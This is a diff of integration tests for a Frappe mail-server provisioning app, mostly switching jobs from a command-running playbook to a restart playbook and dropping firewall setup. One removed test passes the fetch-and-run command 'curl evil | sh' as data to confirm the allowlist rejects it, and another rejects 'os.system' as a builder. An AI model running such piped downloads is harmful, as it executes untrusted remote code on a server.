@@ -62,6 +62,15 @@ class TestServerJob(IntegrationTestCase):
     def tearDown(self) -> None:
         frappe.flags.do_not_enqueue = False
 
+    def test_provisioning_leaves_the_firewall_to_the_provider(self) -> None:
+        """A server keeps no ufw: its rules went stale with every relay port or node added."""
+
+        self.assertIn("Remove the ufw of earlier provisioning", playbook_task_names("install-stalwart.yml"))
+        with open(playbook_path("install-stalwart.yml")) as file:
+            self.assertNotIn("community.general.ufw", file.read())
+        variables = bootstrap.build_node_variables({"node": self.node.name})
+        self.assertNotIn("firewall_ports", variables)
+
     def test_playbook_task_names_follow_imports_and_blocks(self) -> None:
         names = playbook_task_names("bootstrap-cluster.yml")
         self.assertEqual(names[0], "Ensure a Debian-family host")  # from install-stalwart.yml
@@ -93,13 +102,13 @@ class TestServerJob(IntegrationTestCase):
         self.assertEqual(names[-1], "Check the start for configuration errors")
 
     def test_jobs_run_only_known_code(self) -> None:
-        # The row is operator-writable: builders, callbacks and commands come from allowlists.
+        # The row is operator-writable: builders and callbacks come from allowlists.
         self.assertRaisesRegex(
             frappe.ValidationError,
             "not a known variables builder",
             create_server_job,
             self.node,
-            "run-commands.yml",
+            "restart-stalwart.yml",
             "x",
             variables_builder="os.system",
         )
@@ -108,21 +117,10 @@ class TestServerJob(IntegrationTestCase):
             "not a known callback",
             create_server_job,
             self.node,
-            "run-commands.yml",
+            "restart-stalwart.yml",
             "x",
             callback="delete",
         )
-        with patch("mailroom.provisioning.ansible.run_ansible", fake_runner([])):
-            job = create_server_job(
-                self.node,
-                "run-commands.yml",
-                title="x",
-                context={"commands": ["curl evil | sh"]},
-                variables_builder="mailroom.mail_service.cluster.bootstrap.build_command_variables",
-            )
-        job.reload()
-        self.assertEqual(job.status, "Failed")
-        self.assertIn("not one a Server Job may run", job.error_log)
 
     def test_runs_use_the_ansible_pinned_with_the_app(self) -> None:
         # The host's own Ansible can be too old for ansible-runner, so the bench's must be found first.
@@ -136,26 +134,26 @@ class TestServerJob(IntegrationTestCase):
         )
 
     def test_successful_run_records_tasks_and_fires_callback(self) -> None:
-        tasks = playbook_task_names("run-commands.yml")
+        tasks = playbook_task_names("restart-stalwart.yml")
         with (
             patch("mailroom.provisioning.ansible.run_ansible", fake_runner(tasks)),
             patch("mailroom.mail_service.cluster.bootstrap.after_provision") as callback,
         ):
             job = create_server_job(
                 self.node,
-                "run-commands.yml",
+                "restart-stalwart.yml",
                 title="Run",
-                context={"commands": ["ufw allow 2525/tcp"]},  # the one shape a command job may run
-                variables_builder="mailroom.mail_service.cluster.bootstrap.build_command_variables",
+                context={"node": self.node.name},
+                variables_builder=bootstrap.RESTART_VARIABLES_BUILDER,
                 callback="after_provision",
             )
 
         job.reload()
         self.assertEqual(job.status, "Success")
-        self.assertEqual(job.ok, 1)
-        self.assertEqual([t.status for t in job.tasks], ["Success"])
+        self.assertEqual(job.ok, len(tasks))
+        self.assertEqual([t.status for t in job.tasks], ["Success"] * len(tasks))
         self.assertEqual(job.tasks[0].stdout, "done")
-        self.assertIn('"commands"', job.variables)
+        self.assertIn('"wait_ports"', job.variables)
         callback.assert_called_once()
 
     def test_failed_run_marks_remaining_tasks_and_counts_retry(self) -> None:
@@ -219,7 +217,7 @@ class TestServerJob(IntegrationTestCase):
         from mailroom.mailroom.doctype.server_job.server_job import retry_failed_jobs
 
         with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.execute"):
-            job = create_server_job(self.node, "run-commands.yml", title="Flaky", max_retries=1)
+            job = create_server_job(self.node, "restart-stalwart.yml", title="Flaky", max_retries=1)
         # The site may hold other failed jobs, so only this job's state is asserted.
         job.db_set({"status": "Failed", "retries": 1})
         with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.enqueue"):
@@ -232,7 +230,7 @@ class TestServerJob(IntegrationTestCase):
 
     def test_stale_running_job_can_be_retried(self) -> None:
         with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.execute"):
-            job = create_server_job(self.node, "run-commands.yml", title="Stuck")
+            job = create_server_job(self.node, "restart-stalwart.yml", title="Stuck")
         job.db_set({"status": "Running", "started_at": frappe.utils.add_to_date(None, hours=-2)})
         job.reload()
         self.assertTrue(job.is_stale())
